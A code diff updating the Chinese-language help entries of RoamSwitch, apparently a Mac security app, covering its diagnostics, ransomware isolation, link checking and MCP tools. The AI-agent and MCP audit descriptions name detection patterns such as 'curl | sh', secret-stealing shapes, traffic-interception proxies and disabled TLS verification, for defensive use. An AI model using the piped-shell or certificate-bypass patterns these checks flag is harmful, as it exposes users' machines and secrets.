                 • 26. 受信任网络的识别(链路记录)(`trusted_network_identity`，网络防御)：检查当前连接的已登记网络在登记时是否同时记录了链路的加密类型(Open、WPA2 等)。没有记录的旧登记仅凭网关 MAC 被信任，无法察觉冒用相同 MAC、加密更弱的伪造网络，因此不合格。未连接已登记网络时不适用，也不计入评分。在菜单的“已登记的网络”中选择“在当前网络上重新登记，以记录链路”即可修复(名称和防护级别不变)。只读取本机上的登记列表和已知的网关 MAC，不会向外部发送任何通信。
                 • 27. 容器镜像检查的 Alpine 数据（`container_image_map`，系统健壮性）：检查 MCP 工具 `run_container_image_scan` 用来比对 Alpine 镜像的带签名 Alpine 数据是否已安装。数据由应用每周安装一次。未安装期间，对 Alpine 镜像的回答是“未检查”(`no_map`)，不能理解为“没有发现问题”。未安装 docker 时不适用，也不计入得分。只读取一个本地文件，不向网络发送任何内容，也不运行镜像检查。
                 • 等级：100 分 = S，85～99 分 = A，70～84 分 = B，低于 70 分 = C。也可通过 MCP 工具 `get_security_report` 获取。
                 • 得分与预设：得分以“最高安全”预设为理想状态来计算。由设置预设切换的保护，开启时计为通过，关闭时计为未通过。已由现有项目检查的保护不会重复计算。需要 Pro 或前提条件未满足的保护不适用。第 28 项“与预设的差距”(`preset_gap`)不计入得分，它列出当前所选预设与“最高安全”之间的差异。较轻的预设得分较低，是正确的行为。
                 • 保护的运行状态：按防护项（36 项）列出已开启的保护是否真正在运行的窗口。可从菜单（Mac 安全综合诊断 > 🛡️ 保护的运行状态…）打开，也可用综合诊断报告顶部卡片（摘要和未运行的保护）上的“显示所有保护…”打开。状态共五种：已生效、部分生效、未生效、关闭、仅限 Pro。未运行的保护会显示原因代码（如 `pro_not_active`、`helper_not_connected`、`system_extension_not_approved`）以及说明原因和解决方法的句子；根据原因，还会出现“认证 Pro 版…”“批准辅助程序…”“打开系统设置…”按钮。每 15 秒以及点击“重新确认”时重新读取。在没有 Pro 的 Mac 上，仅因默认值而开启的 Pro 功能显示为“仅限 Pro”，不计为故障。有保护未运行时，菜单顶部还会出现一行“⚠️ 有保护未生效(N 项)。查看原因…”。判定使用与菜单标记、通知和 MCP 的 `get_guard_status` 相同的数据。检测数据的更新停止时（`state_stale`）不发通知，只显示在菜单和这个窗口中。 每一行都会说明这项保护监视什么（作用）以及它在菜单的哪里（位置）。没有运行的行还会显示原因、对检测的影响、状况（哪个输入停了、重启的次数和时间、无法读取的文件名称及原因）、带编号的步骤和可以点击的按钮（打开“完全磁盘访问权限”设置、重新启动此项保护、打开此功能等）。菜单提示和通知也以同样的句子开头（名称、作用、输入、原因、影响）。`get_guard_status` 的 readers 中包含最近一次扫描无法读取的示例（skippedSamples：路径和原因，最多 5 个）。
-                • 设置被削弱时的通知（Pro，默认开启）：诊断之后，上次合格（或不适用）而现在不合格的设置，用一条通知告知。涵盖 10 项不会自行变化的设置（SSH、sudo、SIP、Gatekeeper、自动更新、XProtect、浏览器的钓鱼防护、配件连接保护、FileVault、备份新旧）。Wi-Fi、ARP、开放端口这类随时变化的内容，以及结果取决于所连网络的防火墙项目不在其内。无法测量的项目不计入。首次诊断只做记录，同一项目 24 小时内不重复，通知关闭期间发生的削弱在重新开启后也不会通知。不会发送任何数据。可用菜单中的“设置被削弱时通知 (Pro)”关闭，状态显示在 `get_guard_status` 的 configRegressionNotice 中。Linux 版有相同功能（由守护进程在每小时的检查之后执行，不区分 Pro）。
+                • 设置被削弱时的通知（默认开启）：诊断之后，上次合格（或不适用）而现在不合格的设置，用一条通知告知。涵盖 10 项不会自行变化的设置（SSH、sudo、SIP、Gatekeeper、自动更新、XProtect、浏览器的钓鱼防护、配件连接保护、FileVault、备份新旧）。Wi-Fi、ARP、开放端口这类随时变化的内容，以及结果取决于所连网络的防火墙项目不在其内。无法测量的项目不计入。首次诊断只做记录，同一项目 24 小时内不重复，通知关闭期间发生的削弱在重新开启后也不会通知。不会发送任何数据。可用菜单中的“设置被削弱时通知”关闭，状态显示在 `get_guard_status` 的 configRegressionNotice 中。Linux 版有相同功能（由守护进程在每小时的检查之后执行，不区分 Pro）。
+                • 保护已停止或变弱的通知(守卫停止、助手或 Endpoint Security 扩展停止、读不到保护状态、共享服务开关切换失败、Tailscale 出口节点离线或路径未受保护):和 Pro 一样,也发给 Free(横幅和通知历史)。相同的文字 10 分钟内不重复,维护时段内保持安静。检测通知不变。
                 • 浏览器扩展权限检查(菜单中的“🧩 检查浏览器扩展的权限…”): 读取 Chromium 系浏览器扩展的 manifest.json,按权限的组合分级。debugger 为高;所有网站的访问权限加上 webRequest、cookies、tabs 或 scripting 为中;nativeMessaging、proxy、management,以及之后才请求的强权限为信息。以开发者模式加载的扩展,或从商店以外更新的扩展,会附上注记而不是分级。相对于您标记为已确认的状态,出现新扩展或权限增加时会自动通知(通知为 Pro;仅通知,不会停止任何东西)。不进行网络通信,列表只保留在这台 Mac 内。不读取 Firefox。
                 """,
                 recommendation: "请定期打开「综合诊断报告」，按照改进步骤处理带 ⚠️ 的项目，保持 A 级以上。"
@@ -891,9 +927,13 @@ extension RoamSwitchKnowledgeBase {
                 summary: "RoamSwitch.app 内置了 MCP（Model Context Protocol）服务器，Claude 等 AI 助手可以查询 Mac 的安全状况。没有任何工具会更改设置、保护级别、端口或设备。只有三个工具会写入内容，而且只写入各自的记录文件。",
                 details: """
                 • 通信：仅使用本地标准输入输出（stdio）。二进制文件为 `/Applications/RoamSwitch.app/Contents/MacOS/RoamSwitchMCPServer`。
-                • 主要工具（共 43 个）：`get_security_report`（综合诊断）、`verify_security_findings`（重新确认诊断中指出的问题是否仍然存在，只读；用 `change` 区分是已修复还是原本就不适用）、`get_exposed_ports`、`get_guard_status`、`audit_url_safety`、`audit_secrets`、`audit_mcp_configs`（检查 MCP 客户端配置文件中的危险条目（包括读取他人撰写文字的服务器与可执行命令或向外发送数据的服务器同处一份配置，即间接提示注入的前提）；本地、只读；也可在「恶意软件防护」→「🧩 审计 MCP 配置（AI 集成）…」的专用窗口中运行）、`audit_agent_setup`（检查提供给 AI 智能体的指示文件、技能和 OpenClaw 设置中的危险内容，如不可见的 Unicode 字符、指示覆盖、curl | sh、窃取机密的形态；也用同样的规则检查智能体的记忆，并检查已登记项目中的 `.vscode/tasks.json`（打开文件夹时自动运行的任务）和 `.github/workflows`（带机密运行拉取请求的代码、把不可信文字放进脚本、未固定到提交的第三方 Action）；对 Claude Code 的设置（`~/.claude` 以及各已登记项目 `.claude` 文件夹中的 `settings.json` 和 `settings.local.json`），还会检查不经确认就执行一切的权限模式、允许任意命令的过宽许可规则、钩子和被更改的 API 接入点，并指出标记为已确认之后变宽松的设置（删除了禁止规则、增加了宽泛的许可规则或钩子、提高了权限模式、关闭了沙盒）；规则和命令的文字不会出现在结果中；本地、只读；也可在「恶意软件防护」→「🤖 审计 AI 智能体的指示文件…」窗口中运行）、`audit_security_logs`、`get_quarantine_status`、`get_notification_history`、`get_canary_status`、`get_port_anomaly_incidents`、`get_ssh_guard_incidents`（SSH 暴力破解记录与最近的 SSH 登录；只读）、`get_runtime_threat_status`、`get_incident_timeline`（遏制事件历史）、`run_container_image_scan`（通过 docker save 读取一个本地 Alpine、Debian 或 Ubuntu 镜像，将其中的软件包与其发行版和版本对应的 CVE 映射比对；没有映射的发行版和版本会回答为未覆盖；不会在镜像内执行任何东西；只读）、`run_container_version_check`（将正在运行的容器的上游版本（nginx 的 NGINX_VERSION）与上游项目公开的安全公告核对；只读取 docker 的输出，其他环境变量会被丢弃；只读）、`get_detection_coverage`（列出 RoamSwitch 能检测和无法检测的攻击手法，只读）、`get_network_history`（网络历史学习）、`get_system_timeline`（每天记录监听端口、Homebrew 软件包和主要配置文件的哈希，并显示变化，只读）、`get_privilege_escalation_paths`（以调用者的身份运行已安装的 PathScope，返回账户提升为 root 的途径，只读）、`get_access_log_report`（以调用者的身份运行已安装的 AccessScope，返回在可读取的网站服务器、SSH 和认证日志中发现的攻击，只读）、`get_link_guard_status`（链接防护的模式、生效位置、允许和额外拦截列表以及最近 7 天的拦截，只读）、`get_vpn_status`（在不受信任网络上使用 VPN 的设置，此处看不到隧道是否真的已连接）、`verify_fim`（对调用者能读取的关键系统文件重新计算哈希，并与已保存的基线比较，只读）、`run_package_cve_scan`、`run_package_cve_scan_languages`、`run_active_vuln_scan`（仅向 127.0.0.1 发送非破坏性探测）、`run_npm_audit_signatures`（唯一会与外部服务器即 npm 注册表通信的工具，仅限 Pro 且需主动开启）、`get_app_help`（本知识库）。
+                • 主要工具（共 43 个）：`get_security_report`（综合诊断）、`verify_security_findings`（重新确认诊断中指出的问题是否仍然存在，只读；用 `change` 区分是已修复还是原本就不适用）、`get_exposed_ports`、`get_guard_status`、`audit_url_safety`、`audit_secrets`、`audit_mcp_configs`（检查 MCP 客户端配置文件中的危险条目（包括读取他人撰写文字的服务器与可执行命令或向外发送数据的服务器同处一份配置，即间接提示注入的前提）；本地、只读；也可在「恶意软件防护」→「🧩 审计 MCP 配置（AI 集成）…」的专用窗口中运行）、`audit_agent_setup`（检查提供给 AI 智能体的指示文件、技能和 OpenClaw 设置中的危险内容，如不可见的 Unicode 字符、指示覆盖、curl | sh、窃取机密的形态；也用同样的规则检查智能体的记忆，并检查已登记项目中的 `.vscode/tasks.json`（打开文件夹时自动运行的任务）和 `.github/workflows`（带机密运行拉取请求的代码、把不可信文字放进脚本、未固定到提交的第三方 Action）；对 Claude Code 的设置（`~/.claude` 以及各已登记项目 `.claude` 文件夹中的 `settings.json` 和 `settings.local.json`），还会检查不经确认就执行一切的权限模式、允许任意命令的过宽许可规则、钩子和被更改的 API 接入点，并指出标记为已确认之后变宽松的设置（删除了禁止规则、增加了宽泛的许可规则或钩子、提高了权限模式、关闭了沙盒）；规则和命令的文字不会出现在结果中；本地、只读；也可在「恶意软件防护」→「🤖 审计 AI 智能体的指示文件…」窗口中运行）、`audit_security_logs`、`get_quarantine_status`、`get_notification_history`、`get_canary_status`、`get_port_anomaly_incidents`、`get_ssh_guard_incidents`（SSH 暴力破解记录与最近的 SSH 登录；只读）、`get_runtime_threat_status`、`get_incident_timeline`（遏制事件历史）、`run_container_image_scan`（通过 docker save 读取一个本地 Alpine、Debian 或 Ubuntu 镜像，将其中的软件包与其发行版和版本对应的 CVE 映射比对；没有映射的发行版和版本会回答为未覆盖；不会在镜像内执行任何东西；只读）、`run_container_version_check`（将正在运行的容器的上游版本（nginx 的 NGINX_VERSION）与上游项目公开的安全公告核对；只读取 docker 的输出，其他环境变量会被丢弃；只读）、`get_detection_coverage`（列出 RoamSwitch 能检测和无法检测的攻击手法，只读）、`get_network_history`（网络历史学习）、`get_system_timeline`（每天记录监听端口、Homebrew 软件包和主要配置文件的哈希，并显示变化，只读）、`get_privilege_escalation_paths`（以调用者的身份运行已安装的 PathScope，返回账户提升为 root 的途径，只读）、`get_access_log_report`（以调用者的身份运行已安装的 AccessScope，返回在可读取的网站服务器、SSH 和认证日志中发现的攻击，只读）、`get_link_guard_status`（链接防护的模式、生效位置、允许和额外拦截列表以及最近 7 天的拦截，只读）、`get_vpn_status`（在不受信任网络上使用 VPN 的设置，此处看不到隧道是否真的已连接）、`verify_fim`（对调用者能读取的关键系统文件重新计算哈希，并与已保存的基线比较，只读）、`run_package_cve_scan`、`run_package_cve_scan_languages`、`run_active_vuln_scan`（仅向 127.0.0.1 发送非破坏性探测）、`run_npm_audit_signatures`（与 npm 注册表通信，仅限 Pro 且需主动开启）、`get_app_help`（本知识库）。
                 • 进程执行记录（Pro，只读）：`search_exec_events`（搜索启动事件）和 `get_process_tree`（某进程的祖先与后代）。
-                • 资源：`roamswitch://docs/features`、`roamswitch://docs/alerts-and-messages`、`roamswitch://docs/settings-guide`、`roamswitch://docs/troubleshooting`。
+                • 资源：4 份文档（`roamswitch://docs/features`、`roamswitch://docs/alerts-and-messages`、`roamswitch://docs/settings-guide`、`roamswitch://docs/troubleshooting`）、5 个技能（`roamswitch://skills/<名称>`：供 AI 代理逐步判断端口异常提醒、主动扫描与软件包 CVE 的结果、勒索软件与事件时间线，并收尾结果的流程）和 31 份威胁简报（`roamswitch://threat-briefs/<组织>`：国家级攻击者资料，并对应 RoamSwitch 的相关功能）。共 40 项资源。
+                • 其他只读工具：`get_ransomware_entropy_guard_status`（基于熵的批量加密告警，以及您从该防护中排除的程序和文件夹）、`get_browser_credential_watch_status`（其他程序读取浏览器密码和 Cookie 存储的记录，以及您已停止的通知）、`get_sensor_audit_results`（从已配对的 RoamSwitch Sensor 取回的审计结果，不会主动请求审计）、`get_vulnerability_scan_history`（主动扫描的每个探测最近一次在哪个端口运行及其结果）。
+                • audit_url_safety 的网络检查：默认情况下，`audit_url_safety` 只在这台 Mac 上分析，不发送任何内容（`networkChecks` 为 `disabled`）。在链接检查窗口（恶意软件防护 →「🔗 手动检查链接…」；默认关闭）中打开「让 AI 工具（MCP 的 audit_url_safety）也检查重定向目标和邮箱的 DNS」后，对 AI 交来的链接会做与该窗口相同的检查：沿重定向发送 HEAD 请求（最多 5 跳，每跳连接 3 秒、传输 3 秒，不读取页面正文，不带 Cookie 和 Referer，不经过代理）、读取 TLS 证书的起始日期，以及对邮箱地址查询 MX、SPF、DMARC。它绝不连接环回、私有、链路本地、CGNAT、唯一本地或云元数据地址（重定向到这些地址时会停止追踪，并由 `redirectBlockedReason` 说明原因），并限制为每分钟 10 次、URL 最长 2048 个字符、每次调用 30 秒。由于地址由 AI 决定，URL 本身就可能送达其中所指的主机，只有在您接受这一点时才打开。
+                • 暂停的进程与已停止的列表：`get_canary_status` 还会列出检测之后由辅助程序保持暂停的进程（`pausedProcesses`：PID、名称、路径、暂停时间、原因和解除方法）。该列表仅 root 可读，因此由正在运行的 RoamSwitch 应用（Pro）回答；应用没有回答时，`available` 为 false，空列表并不表示没有暂停的进程。`get_guard_status`（`ransomwareEntropyGuard` 条目）和 `get_ransomware_entropy_guard_status` 会显示您从勒索软件防护中排除的程序和文件夹（`userExcludedFolders`），`get_guard_status` 还会显示您为周期性通信和浏览器凭据访问停止的通知（`userExclusions`）。这些都是只读的：修改要在应用中输入管理员密码进行，不能通过 MCP 完成。读取不了的列表会明确标出（`unreadable`、`userExclusionsUnreadable`、`userExcludedFoldersUnreadable` 为 true），这与空列表不同。
+                • 调用记录：每次 `tools/call` 都会记入 `~/Library/Application Support/RoamSwitch/mcp_tool_call_log.jsonl`（权限 0600，保留最新 2000 次）：时间、工具名、参数名（不记录值）、调用如何结束以及耗时。从未结束的调用保持为 `started`。其中的内容不会发送到任何地方。
                 • 语言：回答遵循应用的语言设置。`get_app_help` 可通过 `language` 参数（ja / en / zh-Hans / zh-Hant / ko / de / fr / es / it / pt-PT）指定语言。
                 • 会写入本地状态的工具：`run_active_vuln_scan`（把结果追加到本地扫描历史）、`audit_security_logs`（更新日志模式基准和通知历史）、`run_npm_audit_signatures`（npm 会写入自己的缓存和日志）会写入本地状态，因此它们的 MCP 只读提示为否。它们都不会更改设置或保护级别。
                 • audit_mcp_configs: MCP 服务器的 env 中如果有让通信经由代理的设置（HTTP_PROXY, HTTPS_PROXY, ALL_PROXY）、让其信任额外证书颁发机构的设置（NODE_EXTRA_CA_CERTS, SSL_CERT_FILE, SSL_CERT_DIR, REQUESTS_CA_BUNDLE, CURL_CA_BUNDLE, GIT_SSL_CAINFO）或关闭证书校验的设置（NODE_TLS_REJECT_UNAUTHORIZED=0），也会指出（traffic_interception_env，严重度 medium）。不会显示值，代理只显示 host。这也可能是正确的公司代理设置，提示文字中也会这样说明。
@@ -1206,10 +1246,11 @@ extension RoamSwitchKnowledgeBase {
             LocalizedEntry(
                 id: "alert_ransomware_activity",
                 title: "🚨【紧急自动防护触发】已拦截勒索软件活动",
-                summary: "检测到诱饵（金丝雀）文件被篡改、删除或重命名，并触发了气隙隔离、共享服务停止和可疑进程暂停时显示的紧急通知和弹窗。",
+                summary: "检测到诱饵（金丝雀）文件被篡改、删除或重命名，并触发了气隙隔离、拒绝来自外部的共享连接和可疑进程暂停时显示的紧急通知和弹窗。",
                 details: """
                 • 触发原因：勒索软件等试图加密或破坏用户文件夹中文件的进程活动（或执行了模拟测试）。
-                • 自动防御：阻断所有收发＋关闭 Wi-Fi 无线，停止 SMB / 屏幕共享，暂停可疑进程（SIGSTOP）。紧急弹窗中会显示阻断是否成功、可疑进程以及可能受影响的文件。隔离期间远程登录（SSH）不会停止，由 pf 的全面阻断丢弃来自其他设备的连接。
+                • 自动防御：阻断所有收发＋关闭 Wi-Fi 无线，拒绝来自外部的 SMB / 屏幕共享连接，暂停可疑进程（SIGSTOP）。紧急弹窗中会显示阻断是否成功、可疑进程以及可能受影响的文件。隔离期间远程登录（SSH）不会停止，由 pf 的全面阻断丢弃来自其他设备的连接。
+                • “检测到类似勒索软件的写入，已隔离网络”通知（由熵分析等检查写入模式的规则触发）：在此版本中，这些规则不会停止任何进程。只会断开网络并发出通知，因此写入文件的进程可能仍在运行。上述暂停适用于诱饵文件检测。
                 """,
                 recommendation: """
                 1. 请保存正在编辑的文件，并退出所有可疑应用。
@@ -1421,7 +1462,7 @@ extension RoamSwitchKnowledgeBase {
                 title: "管理已注册网络 & 单独设置保护级别",
                 summary: "将当前连接的网络注册为「家」「工作」「网络共享」等，并为每个网络设置保护级别（信任 / 标准保护 / 最大锁定）。",
                 details: """
-                • 注册：菜单「注册当前网络」→「注册为“家”（信任）」「注册为“工作” (标准保护)」「注册为“网络共享” (标准保护)」「使用自定义名称注册…」。通过网关的 MAC 地址进行识别。
+                • 注册：菜单「注册当前网络」→「注册为“家”（信任）」「注册为“工作”（网络防护级别：标准保护）」「注册为“共享网络”（网络防护级别：标准保护）」「使用自定义名称注册…」。通过网关的 MAC 地址进行识别。
                 • 更改级别：从菜单「当前网络：…」或「已注册网络 (n)」中选择目标网络，然后选择 🟢 / 🟡 / 🔴 级别。
                 • 重命名与删除：「重命名…」「解除注册」「删除注册」。
                 """,
@@ -1550,7 +1591,7 @@ extension RoamSwitchKnowledgeBase {
                 summary: "免费版也可以无限期使用根据网络自动切换保护、28 个项目的综合诊断等基础防御功能以及各类手动诊断工具。Pro 版将解锁自动隔离、实时防御、自主巡查警告等功能。",
                 details: """
                 【免费版】
-                • 根据 Wi-Fi 和网络自动切换三级 pf 数据包过滤，自动停止与恢复共享服务和 AirDrop
+                • 根据 Wi-Fi 和网络自动切换三级 pf 数据包过滤，拒绝外部共享连接并停止 AirDrop，并自动恢复
                 • Mac 安全综合诊断（28 个项目）、XProtect 运行状态确认与文件/应用安全性诊断
                 • 外部公开端口和 USB 设备列表显示
                 • 链接安全性诊断、机密信息与 API 密钥泄露手动审计、剪贴板保护
@@ -1643,7 +1684,7 @@ extension RoamSwitchKnowledgeBase {
                 • Claude Code：`claude mcp add roamswitch /Applications/RoamSwitch.app/Contents/MacOS/RoamSwitchMCPServer`
                 • 其他客户端（如 Codex CLI 等）的步骤：https://roamswitch.com/mcp-setup.html
                 • 回答语言：遵循应用的「语言 / Language」设置。`get_app_help` 可通过 `language` 参数单独指定。
-                • 与 MCP 服务器的通信仅通过本地 stdio 进行。唯一会与外部主机通信的 MCP 工具是仅限 Pro 且需主动开启的 `run_npm_audit_signatures`（npm 注册表）。`run_active_vuln_scan` 探测 127.0.0.1，`get_exposed_ports` 对每个对外开放的端口向 127.0.0.1 发送一次 HTTP GET 以读取响应头。诊断类工具为了查询默认网关的 MAC 地址，可能向局域网内的网关发送一次 ICMP ping。
+                • 与 MCP 服务器的通信仅通过本地 stdio 进行。会与外部主机通信的 MCP 工具有两个：仅限 Pro 且需主动开启的 `run_npm_audit_signatures`（npm 注册表），以及开启网络检查之后的 `audit_url_safety`（沿链接的重定向发送 HEAD 请求，并对邮箱地址做 DNS 查询；默认关闭）。`run_active_vuln_scan` 探测 127.0.0.1，`get_exposed_ports` 对每个对外开放的端口向 127.0.0.1 发送一次 HTTP GET 以读取响应头。诊断类工具为了查询默认网关的 MAC 地址，可能向局域网内的网关发送一次 ICMP ping。
                 """,
                 recommendation: "注册后，只需让 AI「用 RoamSwitch 检查一下这台 Mac 当前的安全状态」，它就会为您讲解综合诊断的结果。"
             ),
@@ -1764,7 +1805,9 @@ extension RoamSwitchKnowledgeBase {
                   - 许可证的激活与解除（仅在用户操作时），以及打开购买页面的操作
                   - 应用更新检查（Sparkle）
                   - ClamAV 病毒库更新（`freshclam`）
-                  - 链接检查中的短链接展开（直接访问目标 URL 本身，不会向分析 API 或开发者发送任何内容）
+                  - 手动链接检查（仅在点击时，向输入的 URL 及其重定向目标发送 HEAD 请求；检查电子邮件地址时，还会查询该域名的 MX、SPF 和 DMARC DNS 记录；不会向分析 API 或开发者发送任何内容）
+                  - MCP 工具 `audit_url_safety`（仅在您于链接检查窗口中打开其网络检查时，默认关闭）：对 AI 交来的链接，发送与手动链接检查相同的 HEAD 请求和 DNS 查询，绝不发往内部地址
+                  - 在「打开链接前先检查」（Pro，默认关闭）中点击短链接（22 个名称）时，向短链接服务发送一次 HEAD（只读取跳转目标，不连接目标页面，不记录 URL 和目标，也不向开发者发送任何内容）
                   - 获取链接保护的威胁情报源、软件包 CVE 映射和漏洞 CVE 映射（威胁情报源每天一次、映射约每周一次；仅接收、签名验证、不发送标识符；链接保护的自动更新可以关闭）
                   - 与用户配置的 VPN、安全 DNS 服务商之间的正常通信
                   - 实证型漏洞验证向 127.0.0.1（本 Mac）发送的非破坏性探测
@@ -1794,7 +1837,9 @@ extension RoamSwitchKnowledgeBase {
                 • 开启后，RoamSwitch 成为默认网页浏览器(macOS 会请你确认)。会记住原来的浏览器，关闭后恢复。
                 • 判定与手动链接检查器的分析相同(这台 Mac 的威胁列表、知名品牌的同形字伪装、子域名伪装、高风险顶级域名)。采用与链接防护相同的结论(允许、警告、拦截)，只有警告和拦截的链接才弹出确认窗口。默认回答是“不打开”。
                 • 没有 Pro 时(例如许可已失效)，不做确认，所有链接都直接交给原来的浏览器。
-                • 不读取邮件正文。应用在内置浏览器中打开的链接以及重定向的目标看不到。不建立任何连接。
+                • 分析未发现问题的链接，还会与本机的路径列表（钓鱼网页的完整 URL）比对。比对只读取本机文件。
+                • 对于短链接（22 个名称），向短链接服务发送一次 HEAD 读取跳转目标，并按目标页面判定。若目标被标记，确认窗口的第一个理由会显示其主机名。无法得知目标时（离线、服务不返回跳转等），仍按以往判定短链接本身。
+                • 不读取邮件正文，也看不到应用在内置浏览器中打开的链接。唯一的通信是：遇到短链接时，向短链接服务发送一次 HEAD。不连接目标页面，不记录 URL 和目标，也不向开发者发送任何内容。其他链接不会产生任何通信。
                 """,
                 recommendation: "通过“恶意软件防护”菜单中的“打开链接前先检查 (Pro)…”开启或关闭。也可以在“系统设置”>“桌面与程序坞”中自行选择默认网页浏览器。预设不会自动切换此设置。"
             ),
